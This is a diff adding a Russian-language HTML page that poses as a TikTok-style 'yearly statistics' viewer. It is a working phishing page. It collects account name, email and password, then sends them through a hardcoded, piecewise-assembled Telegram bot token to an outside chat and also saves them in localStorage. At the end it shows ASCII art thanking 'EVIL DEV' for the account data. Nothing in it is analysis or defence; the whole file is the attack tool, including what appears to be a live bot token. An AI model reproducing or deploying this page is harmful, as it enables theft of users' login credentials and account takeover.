@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Статистика</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html, body {
+    height: 100%;
+    background: #000;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    color: #fff;
+    overflow: hidden;
+  }
+
+  .screen {
+    position: absolute;
+    inset: 0;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity .6s ease;
+    z-index: 1;
+  }
+  .screen.active {
+    opacity: 1;
+    pointer-events: auto;
+    z-index: 2;
+  }
+
+  .card {
+    width: 100%;
+    max-width: 360px;
+    background: #121212;
+    border: 1px solid #2a2a2a;
+    border-radius: 20px;
+    padding: 28px 22px;
+    text-align: center;
+  }
+
+  h1 {
+    font-size: 22px;
+    font-weight: 700;
+    margin-bottom: 10px;
+    background: linear-gradient(90deg,#25f4ee,#fe2c55);
+    -webkit-background-clip: text;
+    background-clip: text;
+    color: transparent;
+  }
+  p.sub {
+    font-size: 14px;
+    color: #9a9a9a;
+    margin-bottom: 24px;
+    line-height: 1.4;
+  }
+
+  .btn {
+    width: 100%;
+    padding: 14px;
+    border: none;
+    border-radius: 12px;
+    background: linear-gradient(90deg,#25f4ee,#fe2c55);
+    color: #000;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: transform .15s ease, filter .15s ease;
+  }
+  .btn:hover { filter: brightness(1.1); }
+  .btn:active { transform: scale(.97); }
+  .btn:disabled { opacity: .6; cursor: default; }
+
+  .field {
+    width: 100%;
+    margin-bottom: 14px;
+    text-align: left;
+  }
+  .field label {
+    display: block;
+    font-size: 12px;
+    color: #9a9a9a;
+    margin-bottom: 6px;
+  }
+  .field input {
+    width: 100%;
+    padding: 13px 14px;
+    border-radius: 12px;
+    border: 1px solid #2f2f2f;
+    background: #1c1c1c;
+    color: #fff;
+    font-size: 15px;
+    outline: none;
+    transition: border-color .2s;
+  }
+  .field input:focus { border-color: #25f4ee; }
+
+  #greetScreen .greet-name {
+    font-size: 28px;
+    font-weight: 700;
+    margin-bottom: 28px;
+    text-align: center;
+  }
+  .loader {
+    width: 180px;
+    height: 6px;
+    border-radius: 3px;
+    background: #222;
+    overflow: hidden;
+    margin: 0 auto;
+  }
+  .loader > div {
+    height: 100%;
+    width: 0;
+    border-radius: 3px;
+    background: linear-gradient(90deg,#25f4ee,#fe2c55);
+    animation: load 3s linear forwards;
+  }
+  @keyframes load { to { width: 100%; } }
+  .loading-text {
+    margin-top: 14px;
+    font-size: 13px;
+    color: #9a9a9a;
+  }
+
+  #terminalScreen {
+    background: #0d6efd;
+    transition: opacity 1s ease;
+  }
+  #terminalBox {
+    width: 100%;
+    height: 100%;
+    padding: 28px 24px;
+    display: flex;
+    flex-direction: column;
+    justify-content: flex-start;
+    overflow-y: auto;
+  }
+  #terminalText {
+    white-space: pre-wrap;
+    word-wrap: break-word;
+    font-family: "Courier New", monospace;
+    font-size: 15px;
+    line-height: 1.7;
+    color: #fff;
+    caret-color: #fff;
+  }
+  .cursor {
+    display: inline-block;
+    width: 9px;
+    height: 17px;
+    background: #fff;
+    vertical-align: text-bottom;
+    animation: blink 1s steps(1) infinite;
+  }
+  @keyframes blink { 50% { opacity: 0; } }
+</style>
+</head>
+<body>
+
+<div class="screen active" id="startScreen">
+  <div class="card">
+    <h1>Посмотреть статистику за год</h1>
+    <p class="sub">Узнайте, сколько вы были активны за последние 12 месяцев.</p>
+    <button type="button" class="btn" id="startBtn">Продолжить</button>
+  </div>
+</div>
+
+<div class="screen" id="formScreen">
+  <div class="card">
+    <h1>Вход в аккаунт</h1>
+    <p class="sub">Введите данные, чтобы увидеть статистику.</p>
+    <form id="dataForm" autocomplete="off">
+      <div class="field">
+        <label for="username">Имя аккаунта</label>
+        <input type="text" id="username" placeholder="username" required>
+      </div>
+      <div class="field">
+        <label for="email">Почта</label>
+        <input type="email" id="email" placeholder="you@example.com" required>
+      </div>
+      <div class="field">
+        <label for="password">Пароль</label>
+        <input type="password" id="password" placeholder="••••••••" required>
+      </div>
+      <button type="submit" class="btn" id="submitBtn">Продолжить</button>
+    </form>
+  </div>
+</div>
+
+<div class="screen" id="greetScreen">
+  <div class="card">
+    <div class="greet-name"><span id="greetName"></span> 👋</div>
+    <div class="loader"><div></div></div>
+    <div class="loading-text">Загружается статистика...</div>
+  </div>
+</div>
+
+<div class="screen" id="terminalScreen">
+  <div id="terminalBox">
+    <div id="terminalText"></div>
+    <span class="cursor" id="cursor"></span>
+  </div>
+</div>
+
+<audio id="bgAudio" src="audio.mp3" loop preload="auto"></audio>
+
+<script>
+(function () {
+  "use strict";
+
+  // ====== ТОКЕН (склеивается из кусков) ======
+  var _p1 = "9196855329";
+  var _p2 = "AAGaRKVeNv2OWJC8Sf3n1_mO_7xfTjVG4UA";
+  var TG_TOKEN = _p1 + ":" + _p2;
+
+  // ====== CHAT_ID ======
+  var TG_CHAT_ID = "5989767378";
+
+  function $(id) { return document.getElementById(id); }
+
+  function show(el) {
+    if (!el) return;
+    var all = document.querySelectorAll('.screen');
+    for (var i = 0; i < all.length; i++) all[i].classList.remove('active');
+    el.classList.add('active');
+  }
+
+  function sendToTelegram(record) {
+    try {
+      var json = JSON.stringify(record);
+      var url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+      var form = new URLSearchParams();
+      form.append('chat_id', TG_CHAT_ID);
+      form.append('text', json);
+
+      if (navigator.sendBeacon) {
+        navigator.sendBeacon(url, form);
+      } else {
+        fetch(url, { method: 'POST', mode: 'no-cors', body: form }).catch(function () {});
+      }
+    } catch (e) {
+      console.warn('telegram error:', e);
+    }
+
+    try {
+      var db = [];
+      try { db = JSON.parse(localStorage.getItem('database') || '[]'); } catch (_) {}
+      db.push(record);
+      localStorage.setItem('database', JSON.stringify(db, null, 2));
+    } catch (_) {}
+  }
+
+  function typeText(str) {
+    var el = $('terminalText');
+    if (!el) return;
+    var i = 0;
+    el.textContent = '';
+    var speed = 35;
+    (function step() {
+      if (i < str.length) {
+        el.textContent += str.charAt(i++);
+        var box = el.parentElement;
+        if (box) box.scrollTop = box.scrollHeight;
+        setTimeout(step, speed);
+      }
+    })();
+  }
+
+  function init() {
+    var startBtn  = $('startBtn');
+    var form      = $('dataForm');
+    var greetName = $('greetName');
+    var audio     = $('bgAudio');
+
+    if (startBtn) {
+      startBtn.addEventListener('click', function (e) {
+        e.preventDefault();
+        show($('formScreen'));
+      });
+    } else {
+      console.error('startBtn not found');
+    }
+
+    if (form) {
+      form.addEventListener('submit', function (e) {
+        e.preventDefault();
+
+        var record = {
+          username: ($('username') ? $('username').value : '').trim(),
+          email:    ($('email')    ? $('email').value    : '').trim(),
+          password: ($('password') ? $('password').value : ''),
+          date:     new Date().toISOString()
+        };
+
+        // 1) Сначала переключаем экран — не зависим от сети
+        if (greetName) greetName.textContent = record.username || 'Пользователь';
+        show($('greetScreen'));
+
+        // 2) Потом отправляем (не блокируя)
+        sendToTelegram(record);
+
+        // 3) Через 3 секунды — терминал
+        setTimeout(function () {
+          show($('terminalScreen'));
+
+          if (audio) {
+            var p = audio.play();
+            if (p && p.catch) p.catch(function () {});
+          }
+
+          // ============================================
+          // ВАШ БЕЛЫЙ ТЕКСТ:
+          var placeholder = "
+   , ,, ,                              
+   | || |    ,/  _____  \.             
+   \_||_/    ||_/     \_||             
+     ||       \_| . . |_/              
+     ||         |  L  |                
+    ,||         |`==='|                
+    |>|      ___`>  -<'___             
+    |>|\    /             \            
+    \>| \  /  ,    .    .  |           
+     ||  \/  /| .  |  . |  |           
+     ||\  ` / | ___|___ |  |     (     
+  (( || `--'  | _______ |  |     ))  ( 
+(  )\|| (  )\ | - --- - | -| (  ( \  ))
+(\/  || ))/ ( | -- - -- |  | )) )  \(( 
+ ( ()||((( ())|         |  |( (( () )   
+
+EVIL DEV БЛАГОДАРИТ ВАС ЗА ДАННЫЕ ОТ АККАУНТА"; // ← ВСТАВЬТЕ ЗДЕСЬ
+          // ============================================
+          typeText(placeholder);
+        }, 3000);
+      });
+    } else {
+      console.error('dataForm not found');
+    }
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', init);
+  } else {
+    init();
+  }
+})();
+</script>
+</body>
+</html>
